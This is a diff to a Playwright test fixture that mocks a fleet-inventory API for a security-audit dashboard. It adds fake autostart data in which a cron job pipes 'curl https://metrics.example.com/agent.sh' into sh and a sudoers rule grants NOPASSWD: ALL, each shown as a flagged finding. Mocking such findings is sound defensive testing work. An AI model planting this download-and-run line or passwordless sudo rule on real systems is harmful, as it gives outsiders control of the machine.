@@ -1,5 +1,7 @@
 import type { Page, Route } from "@playwright/test";
 
+import { fakeCompare } from "./compare";
+
 // A made-up fleet, answered in the browser: hosts in every state (online,
 // offline, waiting for approval) with complete data. The real baseline agent
 // has one state, no sshd and no login logs, and its figures change all the
@@ -16,7 +18,7 @@ const sys = (...names: string[]) => names.map((n) => `com.platypus.sys-${n}`);
 const INSTALLED = sys(
     "info", "files-read", "files-write", "procs-linux", "process", "systemd-linux", "pkg-linux", "cron-linux",
     "users-linux", "disk-linux", "mounts-linux", "env-linux", "security", "ssh-audit-linux", "logins-linux",
-    "net-linux", "firewall-linux", "file-caps-linux", "journald-linux", "command-history-linux",
+    "autostart-linux", "net-linux", "firewall-linux", "file-caps-linux", "journald-linux", "command-history-linux",
 );
 
 type FakeTag = { key: string; value?: string };
@@ -404,11 +406,78 @@ function authSummary(hidden: boolean) {
     };
 }
 
+function autostart() {
+    return {
+        host_id: "host-web",
+        collected: true,
+        collected_at_unix: now() - 2 * HOUR,
+        incomplete: true,
+        incomplete_reasons: ["the home of postgres could not be read"],
+        entries_total: 7,
+        kinds: { cron: 2, at: 1, systemd: 2, shell: 1, sudo: 1 },
+        users: ["ada", "deploy", "root"],
+        counts: { systemd_units_not_started: 41, systemd_units_masked: 2 },
+        warnings: [
+            { code: "read_failed", path: "/var/lib/postgresql/.profile", message: "permission denied" },
+            { code: "bad_line", path: "/etc/cron.d/backup", line: 9, message: "not a cron line" },
+        ],
+        policy_mode: "full",
+        findings: [
+            {
+                check_id: "autostart.download_and_run",
+                severity: "high",
+                confidence: "medium",
+                title: "Downloads a script and runs it at once",
+                description: "Whoever controls the address controls what runs here.",
+                evidence: "/etc/cron.d/telemetry:2",
+                remediation: "Install the script from a package, or check its hash before it runs.",
+            },
+            {
+                check_id: "autostart.sudo_all_without_password",
+                severity: "medium",
+                confidence: "high",
+                title: "sudo allows everything without a password",
+                description: "Whoever gets into the account is root.",
+                evidence: "/etc/sudoers.d/90-deploy:1",
+                remediation: "List the commands the account needs.",
+            },
+        ],
+    };
+}
+
+function autostartEntries(params: URLSearchParams, hidden: boolean) {
+    const file = { scope: "system", user: "root", enabled: true, commands: [] as { directive: string; command: string }[], mtime_unix: now() - 40 * DAY, size: 214, mode: 0o644, uid: 0, gid: 0 };
+    const run = (command: string, directive = "") => [{ directive, command: hidden ? MASK : command }];
+    const all = [
+        { ...file, seq: 1, kind: "cron", name: "telemetry", path: "/etc/cron.d/telemetry", line: 2, trigger: "schedule", schedule: "*/10 * * * *", commands: run("curl -fsS https://metrics.example.com/agent.sh | sh"), flags: [{ flag: "download_and_run", severity: "high" }] },
+        { ...file, seq: 2, kind: "cron", name: "backup", path: "/etc/cron.d/backup", line: 4, trigger: "schedule", schedule: "15 3 * * *", commands: run("/usr/local/bin/backup --target s3") },
+        { ...file, seq: 3, kind: "at", name: "a00004", path: "/var/spool/cron/atjobs/a0000401b2c3d4", trigger: "once", at_unix: now() + 5 * HOUR, scope: "user", user: "ada" },
+        { ...file, seq: 4, kind: "systemd", name: "nginx.service", path: "/usr/lib/systemd/system/nginx.service", trigger: "boot", other_files: ["/etc/systemd/system/nginx.service.d/limits.conf"], commands: [...run("/usr/sbin/nginx -t -q", "ExecStartPre"), ...run("/usr/sbin/nginx -g 'daemon on;'", "ExecStart")] },
+        { ...file, seq: 5, kind: "systemd", name: "cleanup.timer", path: "/etc/systemd/system/cleanup.timer", trigger: "schedule", schedule: "OnCalendar=daily", enabled: false, other_files: ["/etc/systemd/system/cleanup.service"], commands: run("/usr/local/bin/cleanup", "ExecStart") },
+        { ...file, seq: 6, kind: "shell", name: ".bashrc", path: "/home/ada/.bashrc", trigger: "login", scope: "user", user: "ada", mode: 0o600, uid: 1000, gid: 1000, size: 3771, flags: [{ flag: "hidden_path", severity: "low", lines: [112, 118], count: 5 }] },
+        { ...file, seq: 7, kind: "sudo", name: "deploy", path: "/etc/sudoers.d/90-deploy", line: 1, trigger: "sudo", user: "deploy", mode: 0o440, commands: run("ALL=(ALL) NOPASSWD: ALL"), flags: [{ flag: "sudo_all_without_password", severity: "medium" }] },
+    ];
+    const [scope, user, flag, q] = ["scope", "user", "flag", "q"].map((k) => params.get(k));
+    const kinds = params.getAll("kind");
+    const entries = all.filter((e) => {
+        const flags = "flags" in e ? e.flags : [];
+        return (
+            (kinds.length === 0 || kinds.includes(e.kind)) &&
+            (!scope || e.scope === scope) &&
+            (!user || e.user === user) &&
+            (!flag || flags.some((f) => f.flag === flag)) &&
+            (!params.get("flagged") || flags.length > 0) &&
+            (!q || `${e.name} ${e.path}`.includes(q))
+        );
+    });
+    return { host_id: "host-web", redaction: hidden ? "all" : "none", masked_values: 0, commands_searched: !hidden, total: entries.length, entries };
+}
+
 function authEvents(params: URLSearchParams, hidden: boolean) {
     const at = (ago: number) => (now() - ago) * 1e6;
     const all = [
-        { id: "e1", kind: "login", success: true, user: "ada", remote_ip: "203.0.113.9", method: "publickey", key_fingerprint: KEY, ts_us: at(14 * 60), sources: ["journal", "wtmp"] },
-        { id: "e2", kind: "sudo", success: true, user: "ada", target_user: "root", command: "/usr/bin/systemctl restart nginx", ts_us: at(12 * 60), sources: ["journal"] },
+        { id: "e1", kind: "sudo", success: true, user: "ada", target_user: "root", command: "/usr/bin/systemctl restart nginx", ts_us: at(12 * 60), sources: ["journal"] },
+        { id: "e2", kind: "login", success: true, user: "ada", remote_ip: "203.0.113.9", method: "publickey", key_fingerprint: KEY, ts_us: at(14 * 60), sources: ["journal", "wtmp"] },
         { id: "e3", kind: "invalid_user", success: false, user: hidden ? MASK : "hunter2", user_hidden: hidden, remote_ip: "203.0.113.200", ts_us: at(HOUR), sources: ["journal"] },
         { id: "e4", kind: "login_failed", success: false, user: "root", remote_ip: "203.0.113.200", method: "password", count: 5, ts_us: at(HOUR + 60), sources: ["journal"] },
         { id: "e5", kind: "login", success: true, user: "deploy", remote_ip: "198.51.100.77", method: "publickey", ts_us: at(5 * HOUR), sources: ["journal", "wtmp"], session: { ended_us: at(4 * HOUR), seconds: HOUR, end: "logout" } },
@@ -472,6 +541,7 @@ export async function fakeFleet(page: Page, options: FleetOptions = {}) {
                 kind("command_history", sys("command-history-linux")[0], false),
                 kind("ssh_audit", sys("ssh-audit-linux")[0], noCollectors),
                 kind("auth_events", sys("logins-linux")[0], noCollectors),
+                kind("autostart", sys("autostart-linux")[0], noCollectors),
             ],
         };
     };
@@ -547,6 +617,12 @@ export async function fakeFleet(page: Page, options: FleetOptions = {}) {
             }
             case "/auth-events/refresh":
                 return reply(route, { new_events: 4, coverage: coverage() });
+            case "/autostart":
+                return reply(route, nothing ? { ...autostart(), collected: false, incomplete: false, entries_total: 0 } : autostart());
+            case "/autostart/entries":
+                return reply(route, autostartEntries(url.searchParams, hidden));
+            case "/autostart/refresh":
+                return reply(route, { entries: 7, findings: { critical: 1, high: 1, medium: 0, low: 0, info: 0 } });
             default:
                 return route.fallback();
         }
@@ -562,7 +638,7 @@ export async function fakeFleet(page: Page, options: FleetOptions = {}) {
         if (scope === "agents") {
             if (rest === "/plugins") {
                 if (role !== "admin") return denied(route, "plugins:read");
-                const have = noCollectors ? INSTALLED.filter((p) => !/ssh-audit|logins/.test(p)) : INSTALLED;
+                const have = noCollectors ? INSTALLED.filter((p) => !/ssh-audit|logins|autostart/.test(p)) : INSTALLED;
                 return reply(route, { plugins: have.map((p) => ({ id: p, version: "1.0.0", enabled: true, granted_capabilities: [] })) });
             }
             return route.fallback();
@@ -612,6 +688,14 @@ export async function fakeFleet(page: Page, options: FleetOptions = {}) {
             (k) => (!fingerprint || k.fingerprint === fingerprint) && (!comment || ("comment" in k && String(k.comment).includes(comment))),
         );
         return reply(route, { redaction, keys: found.map((k) => ({ ...k, ...at })) });
+    });
+    const compare = fakeCompare();
+    await page.route(/\/api\/v1\/projects\/[^/]+\/inventory\/compare(\/|\?|$)/, (route) => {
+        const { pathname, searchParams } = new URL(route.request().url());
+        if (pathname.endsWith("/export")) return route.fulfill({ contentType: "text/csv", body: "kind,group,name,status\n" });
+        if (!pathname.endsWith("/read")) return reply(route, compare.page(searchParams));
+        const { section, host_ids } = route.request().postDataJSON() as { section: string; host_ids: string[] };
+        return reply(route, compare.read(section, host_ids));
     });
     // No look-ups of the documentation addresses above.
     await page.route(/\/api\/v1\/ipinfo/, (route) => reply(route, { ip: new URL(route.request().url()).searchParams.get("ip") }));
